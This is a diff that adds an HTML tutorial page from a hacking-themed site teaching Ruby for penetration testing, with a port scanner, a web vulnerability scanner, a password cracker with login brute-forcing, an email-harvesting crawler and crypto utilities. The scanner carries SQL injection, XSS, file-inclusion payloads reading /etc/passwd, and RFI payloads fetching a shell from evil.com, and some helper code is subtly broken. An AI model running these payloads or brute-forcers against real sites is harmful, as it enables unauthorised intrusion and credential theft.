@@ -1,0 +1,1235 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ruby Programming - ZERO</title>
+    <link rel="stylesheet" href="../../../css/style.css">
+    <link rel="stylesheet" href="../../../css/emoji.css">
+    <link rel="stylesheet" href="../../../css/comments.css">
+    <link rel="stylesheet" href="../../../css/notifications.css">
+    <link rel="stylesheet" href="../../../css/interactive.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="description" content="Learn Ruby programming for web hacking and automation - ZERO">
+</head>
+<body class="dark-mode">
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <span class="glitch" data-text="ZERO">ZERO</span>
+        </div>
+        <nav>
+            <ul class="main-nav">
+                <li><a href="../../../index.html"><i class="fas fa-home"></i> Home</a></li>
+                <li><a href="../index.html" class="active"><i class="fas fa-code"></i> Programming</a></li>
+                <li><a href="../../tools/index.html"><i class="fas fa-tools"></i> Hacking Tools</a></li>
+                <li><a href="../../security/index.html"><i class="fas fa-shield-alt"></i> Cybersecurity</a></li>
+                <li><a href="../../ai/index.html"><i class="fas fa-brain"></i> AI & ML</a></li>
+                <li><a href="../../tutorials/index.html"><i class="fas fa-book"></i> Tutorials</a></li>
+                <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact</a></li>
+            </ul>
+        </nav>
+        <div class="settings">
+            <div class="theme-toggle">
+                <i class="fas fa-sun"></i>
+                <label class="switch">
+                    <input type="checkbox" id="theme-switch" checked>
+                    <span class="slider round"></span>
+                </label>
+                <i class="fas fa-moon"></i>
+            </div>
+            <div class="language-selector">
+                <select id="language-select">
+                    <option value="en">English</option>
+                    <option value="ar">العربية</option>
+                    <option value="iq">العراقية</option>
+                </select>
+            </div>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="language-content">
+        <section class="hero">
+            <div class="hero-content">
+                <h1 class="glitch-title" data-text="RUBY PROGRAMMING">RUBY PROGRAMMING</h1>
+                <p>Master Ruby for web automation, penetration testing, and security research.</p>
+                <div class="cta-buttons">
+                    <a href="#basics" class="btn primary-btn glow-effect">Ruby Basics <i class="fas fa-arrow-down"></i></a>
+                    <a href="#security" class="btn secondary-btn glow-effect">Security Scripts <i class="fas fa-arrow-down"></i></a>
+                </div>
+            </div>
+            <div class="hero-animation">
+                <div class="matrix-rain"></div>
+            </div>
+        </section>
+
+        <section id="basics" class="ruby-basics">
+            <h2 class="section-title">RUBY BASICS</h2>
+            
+            <div class="basics-grid">
+                <div class="basics-card">
+                    <h3><i class="fas fa-gem"></i> Setup & Environment</h3>
+                    <div class="code-block">
+                        <pre><code># Install Ruby
+# Ubuntu/Debian: sudo apt install ruby ruby-dev
+# CentOS/RHEL: sudo yum install ruby ruby-devel
+# macOS: brew install ruby
+# Windows: Download from rubyinstaller.org
+
+# Verify installation
+ruby -v
+gem -v
+
+# Install RVM (Ruby Version Manager)
+curl -sSL https://get.rvm.io | bash -s stable
+rvm install 3.2.0
+rvm use 3.2.0
+
+# Install Bundler
+gem install bundler
+
+# Create Gemfile
+bundle init
+
+# Install dependencies
+bundle install
+
+# Run Ruby script
+ruby script.rb
+
+# Interactive Ruby (IRB)
+irb</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-code"></i> Core Syntax</h3>
+                    <div class="code-block">
+                        <pre><code># Variables and data types
+name = "ZERO"
+age = 25
+skills = ["Ruby", "Web Security", "Exploitation"]
+
+# Symbols
+status = :active
+
+# Hashes
+config = {
+  host: "localhost",
+  port: 8080,
+  ssl: true
+}
+
+# Functions
+def greet(name)
+  "Hello, #{name}!"
+end
+
+# Classes
+class Hacker
+  attr_accessor :name, :skills
+  
+  def initialize(name, skills)
+    @name = name
+    @skills = skills
+  end
+  
+  def hack
+    "#{@name} is hacking with: #{@skills.join(', ')}"
+  end
+  
+  def add_skill(skill)
+    @skills << skill
+  end
+end
+
+# Usage
+skills = ["Ruby", "Web Security", "Exploitation"]
+zero = Hacker.new("ZERO", skills)
+puts zero.hack
+
+# Blocks and iterators
+skills.each { |skill| puts "Skill: #{skill}" }
+skills.map { |skill| skill.upcase }
+
+# Exception handling
+begin
+  result = 10 / 0
+rescue ZeroDivisionError => e
+  puts "Error: #{e.message}"
+ensure
+  puts "Cleanup code here"
+end
+
+# File operations
+File.read("file.txt")
+File.write("output.txt", "Hello, ZERO!")
+
+# Regular expressions
+text = "Contact us at admin@zero.com"
+email = text.match(/\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/)
+puts email[0] if email</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-network-wired"></i> Networking</h3>
+                    <div class="code-block">
+                        <pre><code>require 'net/http'
+require 'uri'
+require 'socket'
+
+# HTTP requests
+def make_request(url)
+  uri = URI(url)
+  response = Net::HTTP.get_response(uri)
+  response.body
+end
+
+# POST request
+def post_request(url, data)
+  uri = URI(url)
+  http = Net::HTTP.new(uri.host, uri.port)
+  http.use_ssl = uri.scheme == 'https'
+  
+  request = Net::HTTP::Post.new(uri)
+  request.set_form_data(data)
+  
+  response = http.request(request)
+  response.body
+end
+
+# Socket programming
+def test_port(host, port)
+  begin
+    socket = TCPSocket.new(host, port)
+    socket.close
+    true
+  rescue
+    false
+  end
+end
+
+# Port scanner
+def scan_ports(host, start_port, end_port)
+  puts "Scanning #{host} from port #{start_port} to #{end_port}"
+  
+  (start_port..end_port).each do |port|
+    if test_port(host, port)
+      puts "[+] Port #{port} is open"
+    end
+  end
+end
+
+# DNS resolution
+require 'resolv'
+def resolve_domain(domain)
+  Resolv.getaddresses(domain)
+end
+
+# Usage
+scan_ports("192.168.1.1", 80, 100)
+domains = resolve_domain("google.com")
+puts domains</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="security" class="security-scripts">
+            <h2 class="section-title">SECURITY SCRIPTS</h2>
+            
+            <div class="scripts-grid">
+                <div class="script-card">
+                    <h3><i class="fas fa-bug"></i> Web Vulnerability Scanner</h3>
+                    <p>Comprehensive web application security scanner</p>
+                    <div class="code-block">
+                        <pre><code>require 'net/http'
+require 'uri'
+require 'json'
+
+class WebVulnScanner
+  def initialize(target)
+    @target = target
+    @results = []
+    @session_cookies = {}
+  end
+  
+  def scan
+    scan_sql_injection
+    scan_xss
+    scan_lfi
+    scan_rfi
+    scan_open_redirect
+    scan_csrf
+    print_results
+  end
+  
+  private
+  
+  def scan_sql_injection
+    payloads = [
+      "' OR '1'='1",
+      "' UNION SELECT NULL--",
+      "'; DROP TABLE users--",
+      "admin'--",
+      "1' OR '1'='1'--"
+    ]
+    
+    endpoints = ["/login.php", "/search.php", "/user.php", "/admin.php"]
+    
+    endpoints.each do |endpoint|
+      payloads.each do |payload|
+        url = "#{@target}#{endpoint}?id=#{URI.encode_www_form_component(payload)}"
+        response = make_request(url)
+        
+        if detect_sql_error(response)
+          @results << {
+            type: 'SQL Injection',
+            url: url,
+            payload: payload,
+            severity: 'High'
+          }
+        end
+      end
+    end
+  end
+  
+  def scan_xss
+    payloads = [
+      "&lt;script&gt;alert('XSS')&lt;/script&gt;",
+      "&lt;img src=x onerror=alert('XSS')&gt;",
+      "javascript:alert('XSS')",
+      "&lt;svg onload=alert('XSS')&gt;&lt;/svg&gt;",
+      "&lt;iframe src=javascript:alert('XSS')&gt;&lt;/iframe&gt;"
+    ]
+    
+    endpoints = ["/search.php", "/comment.php", "/profile.php", "/contact.php"]
+    
+    endpoints.each do |endpoint|
+      payloads.each do |payload|
+        url = "#{@target}#{endpoint}?q=#{URI.encode_www_form_component(payload)}"
+        response = make_request(url)
+        
+        if response.include?(payload)
+          @results << {
+            type: 'XSS',
+            url: url,
+            payload: payload,
+            severity: 'Medium'
+          }
+        end
+      end
+    end
+  end
+  
+  def scan_lfi
+    payloads = [
+      "../../../etc/passwd",
+      "..\\..\\..\\windows\\system32\\drivers\\etc\\hosts",
+      "....//....//....//etc/passwd",
+      "..%2F..%2F..%2Fetc%2Fpasswd",
+      "/proc/self/environ"
+    ]
+    
+    endpoints = ["/include.php", "/file.php", "/page.php", "/download.php"]
+    
+    endpoints.each do |endpoint|
+      payloads.each do |payload|
+        url = "#{@target}#{endpoint}?file=#{URI.encode_www_form_component(payload)}"
+        response = make_request(url)
+        
+        if response.include?("root:") || response.include?("localhost") || response.include?("PATH=")
+          @results << {
+            type: 'LFI',
+            url: url,
+            payload: payload,
+            severity: 'High'
+          }
+        end
+      end
+    end
+  end
+  
+  def scan_rfi
+    payloads = [
+      "http://evil.com/shell.txt",
+      "ftp://evil.com/shell.txt",
+      "data://text/plain,&lt;?php system('id'); ?&gt;",
+      "php://filter/convert.base64-encode/resource=index.php"
+    ]
+    
+    endpoints = ["/include.php", "/file.php"]
+    
+    endpoints.each do |endpoint|
+      payloads.each do |payload|
+        url = "#{@target}#{endpoint}?file=#{URI.encode_www_form_component(payload)}"
+        response = make_request(url)
+        
+        if response.include?("uid=") || response.include?("&lt;?php")
+          @results << {
+            type: 'RFI',
+            url: url,
+            payload: payload,
+            severity: 'Critical'
+          }
+        end
+      end
+    end
+  end
+  
+  def scan_open_redirect
+    payloads = [
+      "https://evil.com",
+      "//evil.com",
+      "javascript:alert('redirect')",
+      "data:text/html,&lt;script&gt;alert('redirect')&lt;/script&gt;"
+    ]
+    
+    endpoints = ["/redirect.php", "/logout.php", "/login.php"]
+    
+    endpoints.each do |endpoint|
+      payloads.each do |payload|
+        url = "#{@target}#{endpoint}?redirect=#{URI.encode_www_form_component(payload)}"
+        response = make_request(url)
+        
+        if response.include?("Location: #{payload}")
+          @results << {
+            type: 'Open Redirect',
+            url: url,
+            payload: payload,
+            severity: 'Medium'
+          }
+        end
+      end
+    end
+  end
+  
+  def scan_csrf
+    # Check for CSRF tokens
+    endpoints = ["/profile.php", "/change_password.php", "/admin.php"]
+    
+    endpoints.each do |endpoint|
+      url = "#{@target}#{endpoint}"
+      response = make_request(url)
+      
+      if response.include?("csrf") || response.include?("token")
+        @results << {
+          type: 'CSRF Protection',
+          url: url,
+          payload: 'CSRF token found',
+          severity: 'Info'
+        }
+      else
+        @results << {
+          type: 'CSRF Vulnerability',
+          url: url,
+          payload: 'No CSRF protection',
+          severity: 'Medium'
+        }
+      end
+    end
+  end
+  
+  def make_request(url)
+    uri = URI(url)
+    http = Net::HTTP.new(uri.host, uri.port)
+    http.use_ssl = uri.scheme == 'https'
+    http.read_timeout = 10
+    
+    request = Net::HTTP::Get.new(uri)
+    request['User-Agent'] = 'ZERO-Scanner/1.0'
+    
+    # Add session cookies if available
+    @session_cookies.each { |k, v| request[k] = v }
+    
+    response = http.request(request)
+    response.body
+  rescue => e
+    puts "Error making request to #{url}: #{e.message}"
+    ""
+  end
+  
+  def detect_sql_error(response)
+    errors = [
+      "mysql_fetch_array",
+      "ORA-01756",
+      "SQL syntax",
+      "mysql_num_rows",
+      "PostgreSQL",
+      "SQLServer JDBC Driver"
+    ]
+    
+    errors.any? { |error| response.downcase.include?(error.downcase) }
+  end
+  
+  def print_results
+    puts "\n=== VULNERABILITY SCAN RESULTS ==="
+    @results.each do |result|
+      puts "[#{result[:severity]}] #{result[:type]}"
+      puts "URL: #{result[:url]}"
+      puts "Payload: #{result[:payload]}"
+      puts "---"
+    end
+  end
+end
+
+# Usage
+scanner = WebVulnScanner.new("https://vulnerable-site.com")
+scanner.scan</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-key"></i> Password Cracker</h3>
+                    <p>Advanced password cracking and hash analysis</p>
+                    <div class="code-block">
+                        <pre><code>require 'digest'
+require 'securerandom'
+
+class PasswordCracker
+  def initialize(wordlist_file = nil)
+    @wordlist = load_wordlist(wordlist_file)
+    @hash_algorithms = ['md5', 'sha1', 'sha256', 'sha512']
+  end
+  
+  def crack_hash(hash, algorithm = 'md5')
+    @wordlist.each do |word|
+      hashed_word = hash_string(word, algorithm)
+      if hashed_word == hash
+        return {
+          password: word,
+          algorithm: algorithm,
+          hash: hash
+        }
+      end
+    end
+    nil
+  end
+  
+  def crack_multiple_hashes(hashes, algorithm = 'md5')
+    results = []
+    hashes.each do |hash|
+      result = crack_hash(hash, algorithm)
+      results << result if result
+    end
+    results
+  end
+  
+  def generate_wordlist(min_length = 4, max_length = 8, chars = 'abcdefghijklmnopqrstuvwxyz0123456789')
+    wordlist = []
+    generate_combinations(chars, min_length, max_length, '', wordlist)
+    wordlist
+  end
+  
+  def rainbow_table(algorithm = 'md5', max_length = 6)
+    rainbow_table = {}
+    chars = 'abcdefghijklmnopqrstuvwxyz0123456789'
+    
+    (1..max_length).each do |length|
+      combinations = generate_combinations(chars, length, length, '', [])
+      combinations.each do |word|
+        hash = hash_string(word, algorithm)
+        rainbow_table[hash] = word
+      end
+    end
+    
+    rainbow_table
+  end
+  
+  def brute_force_login(target, username, password_field = 'password', username_field = 'username')
+    results = []
+    
+    @wordlist.each do |password|
+      post_data = {
+        username_field => username,
+        password_field => password
+      }
+      
+      response = make_login_request(target, post_data)
+      
+      if login_successful?(response)
+        results << {
+          username: username,
+          password: password,
+          url: target
+        }
+        break
+      end
+    end
+    
+    results
+  end
+  
+  def hash_analysis(hash)
+    analysis = {
+      length: hash.length,
+      possible_algorithms: []
+    }
+    
+    # Determine possible algorithms based on hash length
+    case hash.length
+    when 32
+      analysis[:possible_algorithms] << 'md5'
+    when 40
+      analysis[:possible_algorithms] << 'sha1'
+    when 64
+      analysis[:possible_algorithms] << 'sha256'
+    when 128
+      analysis[:possible_algorithms] << 'sha512'
+    end
+    
+    analysis
+  end
+  
+  def generate_strong_password(length = 16, include_symbols = true)
+    chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789'
+    chars += '!@#$%^&*()_+-=[]{}|;:,.<>?' if include_symbols
+    
+    SecureRandom.alphanumeric(length)
+  end
+  
+  def password_strength(password)
+    score = 0
+    feedback = []
+    
+    # Length check
+    if password.length >= 8
+      score += 1
+    else
+      feedback << 'Password should be at least 8 characters'
+    end
+    
+    # Character variety checks
+    score += 1 if password.match(/[a-z]/)
+    score += 1 if password.match(/[A-Z]/)
+    score += 1 if password.match(/[0-9]/)
+    score += 1 if password.match(/[^A-Za-z0-9]/)
+    
+    # Common password check
+    common_passwords = ['password', '123456', 'admin', 'root', 'test']
+    if common_passwords.include?(password.downcase)
+      score = 0
+      feedback << 'Avoid common passwords'
+    end
+    
+    strength = case score
+               when 0..1 then 'Weak'
+               when 2..3 then 'Medium'
+               else 'Strong'
+               end
+    
+    {
+      score: score,
+      strength: strength,
+      feedback: feedback
+    }
+  end
+  
+  private
+  
+  def load_wordlist(file)
+    if file && File.exist?(file)
+      File.readlines(file).map(&:chomp)
+    else
+      [
+        'password', '123456', 'admin', 'root', 'test',
+        'qwerty', 'letmein', 'welcome', 'monkey', 'dragon'
+      ]
+    end
+  end
+  
+  def hash_string(input, algorithm)
+    case algorithm.downcase
+    when 'md5'
+      Digest::MD5.hexdigest(input)
+    when 'sha1'
+      Digest::SHA1.hexdigest(input)
+    when 'sha256'
+      Digest::SHA256.hexdigest(input)
+    when 'sha512'
+      Digest::SHA512.hexdigest(input)
+    else
+      raise "Unsupported algorithm: #{algorithm}"
+    end
+  end
+  
+  def generate_combinations(chars, min_length, max_length, current, wordlist)
+    wordlist << current if current.length >= min_length
+    
+    if current.length < max_length
+      chars.each_char do |char|
+        generate_combinations(chars, min_length, max_length, current + char, wordlist)
+      end
+    end
+  end
+  
+  def make_login_request(url, post_data)
+    uri = URI(url)
+    http = Net::HTTP.new(uri.host, uri.port)
+    http.use_ssl = uri.scheme == 'https'
+    
+    request = Net::HTTP::Post.new(uri)
+    request.set_form_data(post_data)
+    request['User-Agent'] = 'ZERO-Cracker/1.0'
+    
+    response = http.request(request)
+    {
+      body: response.body,
+      code: response.code
+    }
+  rescue => e
+    puts "Error making login request: #{e.message}"
+    { body: '', code: '500' }
+  end
+  
+  def login_successful?(response)
+    # Check for common success indicators
+    success_indicators = ['welcome', 'dashboard', 'logout', 'profile', 'admin']
+    failure_indicators = ['invalid', 'incorrect', 'failed', 'error', 'login']
+    
+    body = response[:body].downcase
+    
+    success_indicators.any? { |indicator| body.include?(indicator) } &&
+      !failure_indicators.any? { |indicator| body.include?(indicator) }
+  end
+end
+
+# Usage examples
+cracker = PasswordCracker.new
+
+# Crack single hash
+hash = "5f4dcc3b5aa765d61d8327deb882cf99" # "password" in MD5
+result = cracker.crack_hash(hash, 'md5')
+if result
+  puts "Password found: #{result[:password]}"
+end
+
+# Generate rainbow table
+rainbow_table = cracker.rainbow_table('md5', 4)
+puts "Rainbow table generated with #{rainbow_table.length} entries"
+
+# Password strength analysis
+strength = cracker.password_strength("MyPassword123!")
+puts "Password strength: #{strength[:strength]}"
+puts "Feedback: #{strength[:feedback].join(', ')}"
+
+# Generate strong password
+strong_password = cracker.generate_strong_password(20, true)
+puts "Strong password: #{strong_password}"</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-spider"></i> Web Crawler</h3>
+                    <p>Advanced web crawling and reconnaissance</p>
+                    <div class="code-block">
+                        <pre><code>require 'net/http'
+require 'uri'
+require 'nokogiri'
+require 'json'
+
+class WebCrawler
+  def initialize(base_url, max_pages = 100)
+    @base_url = base_url
+    @max_pages = max_pages
+    @visited_urls = []
+    @found_emails = []
+    @found_links = []
+    @found_forms = []
+  end
+  
+  def crawl
+    crawl_page(@base_url)
+    print_results
+  end
+  
+  private
+  
+  def crawl_page(url)
+    return if @visited_urls.length >= @max_pages || @visited_urls.include?(url)
+    
+    @visited_urls << url
+    puts "Crawling: #{url}"
+    
+    html = fetch_page(url)
+    return unless html
+    
+    extract_emails(html)
+    links = extract_links(html)
+    forms = extract_forms(html)
+    
+    @found_forms.concat(forms)
+    
+    links.each do |link|
+      if valid_url?(link) && !@visited_urls.include?(link)
+        crawl_page(link)
+      end
+    end
+  end
+  
+  def fetch_page(url)
+    uri = URI(url)
+    http = Net::HTTP.new(uri.host, uri.port)
+    http.use_ssl = uri.scheme == 'https'
+    http.read_timeout = 10
+    
+    request = Net::HTTP::Get.new(uri)
+    request['User-Agent'] = 'ZERO-Crawler/1.0'
+    
+    response = http.request(request)
+    response.body if response.code == '200'
+  rescue => e
+    puts "Error fetching #{url}: #{e.message}"
+    nil
+  end
+  
+  def extract_emails(html)
+    email_pattern = /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/
+    emails = html.scan(email_pattern)
+    
+    emails.each do |email|
+      @found_emails << email unless @found_emails.include?(email)
+    end
+  end
+  
+  def extract_links(html)
+    doc = Nokogiri::HTML(html)
+    links = []
+    
+    doc.css('a[href]').each do |link|
+      href = link['href']
+      if href.start_with?('http')
+        links << href
+      elsif href.start_with?('/')
+        links << "#{@base_url}#{href}"
+      end
+    end
+    
+    links.uniq
+  end
+  
+  def extract_forms(html)
+    doc = Nokogiri::HTML(html)
+    forms = []
+    
+    doc.css('form').each do |form|
+      form_data = {
+        action: form['action'] || '',
+        method: form['method'] || 'GET',
+        inputs: []
+      }
+      
+      form.css('input').each do |input|
+        form_data[:inputs] << {
+          name: input['name'] || '',
+          type: input['type'] || 'text',
+          value: input['value'] || ''
+        }
+      end
+      
+      forms << form_data
+    end
+    
+    forms
+  end
+  
+  def valid_url?(url)
+    parsed_url = URI(url)
+    base_parsed = URI(@base_url)
+    
+    parsed_url.host == base_parsed.host
+  rescue URI::InvalidURIError
+    false
+  end
+  
+  def print_results
+    puts "\n=== CRAWLING RESULTS ==="
+    puts "Visited URLs: #{@visited_urls.length}"
+    puts "Found Emails: #{@found_emails.length}"
+    puts "Found Links: #{@found_links.length}"
+    puts "Found Forms: #{@found_forms.length}"
+    
+    puts "\nEmails found:"
+    @found_emails.each { |email| puts "  #{email}" }
+    
+    puts "\nForms found:"
+    @found_forms.each_with_index do |form, index|
+      puts "  Form #{index + 1}:"
+      puts "    Action: #{form[:action]}"
+      puts "    Method: #{form[:method]}"
+      puts "    Inputs: #{form[:inputs].map { |i| "#{i[:name]}(#{i[:type]})" }.join(', ')}"
+    end
+  end
+end
+
+class AdvancedCrawler < WebCrawler
+  def initialize(base_url, max_pages = 100)
+    super(base_url, max_pages)
+    @subdomains = []
+    @technologies = []
+  end
+  
+  def crawl
+    discover_subdomains
+    super
+    detect_technologies
+    print_advanced_results
+  end
+  
+  private
+  
+  def discover_subdomains
+    common_subdomains = ['www', 'admin', 'api', 'dev', 'test', 'staging', 'mail', 'ftp']
+    
+    common_subdomains.each do |subdomain|
+      url = "https://#{subdomain}.#{extract_domain(@base_url)}"
+      if test_url(url)
+        @subdomains << url
+        puts "Found subdomain: #{url}"
+      end
+    end
+  end
+  
+  def detect_technologies
+    @visited_urls.each do |url|
+      html = fetch_page(url)
+      next unless html
+      
+      # Detect common technologies
+      @technologies << 'WordPress' if html.include?('wp-content')
+      @technologies << 'Drupal' if html.include?('drupal')
+      @technologies << 'Joomla' if html.include?('joomla')
+      @technologies << 'Laravel' if html.include?('laravel')
+      @technologies << 'Rails' if html.include?('rails')
+      @technologies << 'Django' if html.include?('django')
+      @technologies << 'ASP.NET' if html.include?('asp.net')
+      @technologies << 'PHP' if html.include?('php')
+    end
+    
+    @technologies.uniq!
+  end
+  
+  def extract_domain(url)
+    URI(url).host
+  end
+  
+  def test_url(url)
+    uri = URI(url)
+    http = Net::HTTP.new(uri.host, uri.port)
+    http.use_ssl = uri.scheme == 'https'
+    http.read_timeout = 5
+    
+    request = Net::HTTP::Get.new(uri)
+    response = http.request(request)
+    response.code == '200'
+  rescue
+    false
+  end
+  
+  def print_advanced_results
+    puts "\n=== ADVANCED CRAWLING RESULTS ==="
+    puts "Subdomains found: #{@subdomains.length}"
+    puts "Technologies detected: #{@technologies.join(', ')}"
+    
+    puts "\nSubdomains:"
+    @subdomains.each { |subdomain| puts "  #{subdomain}" }
+  end
+end
+
+# Usage
+crawler = AdvancedCrawler.new("https://example.com", 10)
+crawler.crawl</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-lock"></i> Encryption Tools</h3>
+                    <p>Cryptographic functions and secure communication</p>
+                    <div class="code-block">
+                        <pre><code>require 'openssl'
+require 'base64'
+require 'securerandom'
+
+class CryptoUtils
+  # AES Encryption
+  def self.encrypt_aes(data, key, algorithm = 'AES-256-CBC')
+    cipher = OpenSSL::Cipher.new(algorithm)
+    cipher.encrypt
+    cipher.key = key
+    iv = cipher.random_iv
+    
+    encrypted = cipher.update(data) + cipher.final
+    Base64.strict_encode64(iv + encrypted)
+  end
+  
+  def self.decrypt_aes(encrypted_data, key, algorithm = 'AES-256-CBC')
+    cipher = OpenSSL::Cipher.new(algorithm)
+    cipher.decrypt
+    cipher.key = key
+    
+    data = Base64.strict_decode64(encrypted_data)
+    iv_length = cipher.iv_len
+    iv = data[0, iv_length]
+    encrypted = data[iv_length..-1]
+    
+    cipher.iv = iv
+    cipher.update(encrypted) + cipher.final
+  end
+  
+  # RSA Key Generation
+  def self.generate_rsa_key_pair(bits = 2048)
+    private_key = OpenSSL::PKey::RSA.generate(bits)
+    public_key = private_key.public_key
+    
+    {
+      private: private_key.to_pem,
+      public: public_key.to_pem
+    }
+  end
+  
+  # RSA Encryption
+  def self.encrypt_rsa(data, public_key)
+    key = OpenSSL::PKey::RSA.new(public_key)
+    encrypted = key.public_encrypt(data)
+    Base64.strict_encode64(encrypted)
+  end
+  
+  def self.decrypt_rsa(encrypted_data, private_key)
+    key = OpenSSL::PKey::RSA.new(private_key)
+    data = Base64.strict_decode64(encrypted_data)
+    key.private_decrypt(data)
+  end
+  
+  # Password Hashing
+  def self.hash_password(password, salt = nil)
+    salt ||= SecureRandom.hex(16)
+    hash = Digest::SHA256.hexdigest(password + salt)
+    "#{salt}:#{hash}"
+  end
+  
+  def self.verify_password(password, hashed_password)
+    salt, hash = hashed_password.split(':')
+    return false unless salt && hash
+    
+    Digest::SHA256.hexdigest(password + salt) == hash
+  end
+  
+  # XOR Encryption
+  def self.xor_encrypt(data, key)
+    result = ''
+    data.each_byte.with_index do |byte, i|
+      result += (byte ^ key[i % key.length].ord).chr
+    end
+    Base64.strict_encode64(result)
+  end
+  
+  def self.xor_decrypt(encrypted_data, key)
+    data = Base64.strict_decode64(encrypted_data)
+    xor_encrypt(data, key) # XOR is symmetric
+  end
+  
+  # Hash Functions
+  def self.hash_md5(data)
+    Digest::MD5.hexdigest(data)
+  end
+  
+  def self.hash_sha1(data)
+    Digest::SHA1.hexdigest(data)
+  end
+  
+  def self.hash_sha256(data)
+    Digest::SHA256.hexdigest(data)
+  end
+  
+  def self.hash_sha512(data)
+    Digest::SHA512.hexdigest(data)
+  end
+  
+  # HMAC
+  def self.hmac(data, key, algorithm = 'sha256')
+    OpenSSL::HMAC.hexdigest(algorithm, key, data)
+  end
+  
+  # Generate Random Data
+  def self.generate_random_bytes(length = 32)
+    SecureRandom.hex(length)
+  end
+  
+  def self.generate_random_string(length = 16, chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789')
+    Array.new(length) { chars[SecureRandom.random_number(chars.length)] }.join
+  end
+  
+  # Certificate Generation
+  def self.generate_self_signed_certificate(common_name = 'localhost', days = 365)
+    key = OpenSSL::PKey::RSA.new(2048)
+    
+    cert = OpenSSL::X509::Certificate.new
+    cert.version = 2
+    cert.serial = SecureRandom.random_number(2**64)
+    cert.subject = OpenSSL::X509::Name.parse("/CN=#{common_name}")
+    cert.issuer = cert.subject
+    cert.public_key = key.public_key
+    cert.not_before = Time.now
+    cert.not_after = Time.now + (days * 24 * 60 * 60)
+    
+    cert.sign(key, OpenSSL::Digest::SHA256.new)
+    
+    {
+      certificate: cert.to_pem,
+      private_key: key.to_pem
+    }
+  end
+  
+  # SSL/TLS Testing
+  def self.test_ssl_connection(host, port = 443)
+    begin
+      socket = TCPSocket.new(host, port)
+      ssl_socket = OpenSSL::SSL::SSLSocket.new(socket)
+      ssl_socket.connect
+      
+      cert = ssl_socket.peer_cert
+      {
+        success: true,
+        subject: cert.subject.to_s,
+        issuer: cert.issuer.to_s,
+        valid_from: cert.not_before,
+        valid_until: cert.not_after,
+        version: cert.version,
+        serial: cert.serial.to_s
+      }
+    rescue => e
+      {
+        success: false,
+        error: e.message
+      }
+    ensure
+      ssl_socket&.close
+      socket&.close
+    end
+  end
+end
+
+# Usage examples
+message = "Secret message from ZERO"
+key = "ZERO_SECRET_KEY_32_CHARS_LONG"
+
+# AES Encryption
+encrypted = CryptoUtils.encrypt_aes(message, key)
+decrypted = CryptoUtils.decrypt_aes(encrypted, key)
+puts "AES Encrypted: #{encrypted}"
+puts "AES Decrypted: #{decrypted}"
+
+# RSA Encryption
+key_pair = CryptoUtils.generate_rsa_key_pair
+rsa_encrypted = CryptoUtils.encrypt_rsa(message, key_pair[:public])
+rsa_decrypted = CryptoUtils.decrypt_rsa(rsa_encrypted, key_pair[:private])
+puts "RSA Encrypted: #{rsa_encrypted}"
+puts "RSA Decrypted: #{rsa_decrypted}"
+
+# Password Hashing
+password = "mypassword123"
+hashed = CryptoUtils.hash_password(password)
+is_valid = CryptoUtils.verify_password(password, hashed)
+puts "Password Hash: #{hashed}"
+puts "Password Valid: #{is_valid}"
+
+# XOR Encryption
+xor_encrypted = CryptoUtils.xor_encrypt(message, key)
+xor_decrypted = CryptoUtils.xor_decrypt(xor_encrypted, key)
+puts "XOR Encrypted: #{xor_encrypted}"
+puts "XOR Decrypted: #{xor_decrypted}"
+
+# SSL Testing
+ssl_result = CryptoUtils.test_ssl_connection("google.com")
+if ssl_result[:success]
+  puts "SSL Certificate: #{ssl_result[:subject]}"
+  puts "Valid until: #{ssl_result[:valid_until]}"
+else
+  puts "SSL Error: #{ssl_result[:error]}"
+end</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="resources">
+            <h2 class="section-title">LEARNING RESOURCES</h2>
+            
+            <div class="resources-grid">
+                <div class="resource-card">
+                    <h3><i class="fas fa-book"></i> Essential Gems</h3>
+                    <ul>
+                        <li><strong>nokogiri</strong> - HTML/XML parser</li>
+                        <li><strong>mechanize</strong> - Web automation</li>
+                        <li><strong>net-ssh</strong> - SSH client</li>
+                        <li><strong>bcrypt</strong> - Password hashing</li>
+                        <li><strong>rspec</strong> - Testing framework</li>
+                        <li><strong>bundler</strong> - Dependency management</li>
+                        <li><strong>rake</strong> - Task automation</li>
+                        <li><strong>sinatra</strong> - Web framework</li>
+                    </ul>
+                </div>
+
+                <div class="resource-card">
+                    <h3><i class="fas fa-link"></i> Useful Links</h3>
+                    <ul>
+                        <li><a href="https://ruby-doc.org/" target="_blank">Ruby Documentation</a></li>
+                        <li><a href="https://rubygems.org/" target="_blank">RubyGems</a></li>
+                        <li><a href="https://rvm.io/" target="_blank">RVM</a></li>
+                        <li><a href="https://rubyinstaller.org/" target="_blank">RubyInstaller</a></li>
+                        <li><a href="https://www.ruby-lang.org/" target="_blank">Ruby Language</a></li>
+                    </ul>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">
+                <span class="glitch" data-text="ZERO">ZERO</span>
+                <p>The ultimate resource for hackers and programmers</p>
+            </div>
+            <div class="footer-links">
+                <div class="footer-column">
+                    <h3>Navigation</h3>
+                    <ul>
+                        <li><a href="../../../index.html">Home</a></li>
+                        <li><a href="../index.html">Programming</a></li>
